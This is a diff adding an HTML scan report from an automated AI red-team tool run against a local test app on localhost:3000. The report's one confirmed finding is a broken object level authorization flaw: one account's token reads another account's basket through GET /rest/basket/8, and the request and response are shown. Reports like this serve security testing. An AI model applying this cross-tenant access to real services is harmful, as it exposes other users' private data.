@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><title>Red-Team Swarm — scan 39ee30af</title>
+<style>
+  body{background:#0b0f17;color:#e5e7eb;font:14px/1.5 ui-monospace,Menlo,Consolas,monospace;margin:0;padding:32px}
+  h1{font-size:18px;margin:0 0 4px} .sub{color:#94a3b8;margin-bottom:24px}
+  .card{background:#111827;border:1px solid #1f2937;border-radius:10px;padding:16px;margin-bottom:16px}
+  .head{display:flex;gap:10px;align-items:center;margin-bottom:6px}
+  .badge{color:#fff;font-weight:700;padding:2px 8px;border-radius:999px;font-size:11px;letter-spacing:.5px}
+  .type{font-weight:700} .squad{color:#38bdf8} .owasp{color:#64748b;margin-left:auto;font-size:12px}
+  .loc{color:#cbd5e1;margin-bottom:6px} .oracle{color:#a7f3d0;margin-bottom:6px}
+  .note{color:#e5e7eb;margin:8px 0}
+  details{margin-top:8px} summary{cursor:pointer;color:#93c5fd}
+  pre{background:#0b0f17;border:1px solid #1f2937;border-radius:8px;padding:12px;overflow:auto;white-space:pre-wrap}
+</style></head><body>
+  <h1>AI Red-Team Swarm — scan report</h1>
+  <div class="sub">scan 39ee30af-7026-43a9-b07d-92c596360312 &middot; target http://localhost:3000 &middot; 1 finding(s) &middot; discovery &amp; proof only</div>
+  
+        <div class="card">
+          <div class="head">
+            <span class="badge" style="background:#dc2626">CONFIRMED</span>
+            <span class="type">bola-cross-tenant</span>
+            <span class="squad">SaaSLogic</span>
+            <span class="owasp">API1:2023-Broken Object Level Authorization</span>
+          </div>
+          <div class="loc">GET /rest/basket/8 &middot; http://localhost:3000</div>
+          <div class="oracle">oracle <b>multi-session-diff</b> &rarr;
+            <b style="color:#dc2626">pass</b>
+            — actor token read victim basket id=8 (owner UserId=28, actor UserId=27) — cross-tenant read</div>
+          <div class="note">account A&#x27;s token returns 200 and the body is account B&#x27;s basket (owner != A)</div>
+          <details><summary>Request</summary><pre>GET http://localhost:3000/rest/basket/8
+Authorization: Bearer eyJ0eXAiO...&lt;redacted&gt;</pre></details>
+          <details><summary>Response</summary><pre>HTTP 200
+
+{&quot;status&quot;:&quot;success&quot;,&quot;data&quot;:{&quot;id&quot;:8,&quot;coupon&quot;:null,&quot;UserId&quot;:28,&quot;createdAt&quot;:&quot;2026-12-25T02:46:03.165Z&quot;,&quot;updatedAt&quot;:&quot;2026-12-25T02:46:03.165Z&quot;,&quot;Products&quot;:[]}}</pre></details>
+        </div>
+</body></html>
